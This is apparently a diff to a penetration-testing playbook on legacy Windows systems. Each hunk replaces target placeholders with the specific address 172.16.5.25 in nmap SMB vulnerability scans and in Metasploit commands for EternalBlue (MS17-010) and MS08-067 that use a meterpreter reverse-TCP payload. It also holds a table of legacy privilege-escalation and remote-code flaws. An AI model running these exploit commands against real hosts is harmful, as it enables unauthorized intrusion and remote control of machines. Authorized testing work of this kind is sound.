@@ -23,7 +23,7 @@ Identify and safely exploit legacy Windows systems. These systems lack modern se
 
 ```bash
 # Nmap OS Detection & Vulnerability Scanning
-nmap -O -sV -p 139,445 --script smb-vuln-ms08-067,smb-vuln-ms17-010 <TARGET_IP>
+nmap -O -sV -p 139,445 --script smb-vuln-ms08-067,smb-vuln-ms17-010 172.16.5.25
 ```
 
 ## Manual
@@ -84,22 +84,22 @@ wmic os get Caption, Version, BuildNumber
 
 ### CHECK
 ```bash
-nmap -p 445 --script smb-vuln-ms17-010 <TARGET_IP>
-nmap -p 445 --script smb-vuln-ms08-067 <TARGET_IP>
+nmap -p 445 --script smb-vuln-ms17-010 172.16.5.25
+nmap -p 445 --script smb-vuln-ms08-067 172.16.5.25
 ```
 
 ### EXPLOIT
 ```bash
 # Metasploit EternalBlue (MS17-010)
 use exploit/windows/smb/ms17_010_eternalblue
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 set PAYLOAD windows/x64/meterpreter/reverse_tcp
 # NOTE: Use x86 payload for 32-bit systems (XP, 2003, 32-bit 2008)
 exploit
 
 # Metasploit MS08-067 (NetAPI)
 use exploit/windows/smb/ms08_067_netapi
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 set TARGET <Select appropriate OS target from list>
 exploit
 ```
@@ -191,7 +191,7 @@ LEGACY OS ASSESSMENT
 |---|---|
 | OS Version | `wmic os get Caption, Version` |
 | Architecture | `wmic os get OSArchitecture` |
-| SMB Vuln Scan | `nmap -p 445 --script smb-vuln-* <IP>` |
+| SMB Vuln Scan | `nmap -p 445 --script smb-vuln-* 172.16.5.25` |
 | Exploit Suggester | `windows-exploit-suggester.py` / `Sherlock.ps1` |
 | Legacy Kernel | MS11-046, MS15-051, MS16-032 |
 | Legacy RCE | MS08-067 (NetAPI), MS17-010 (EternalBlue) |
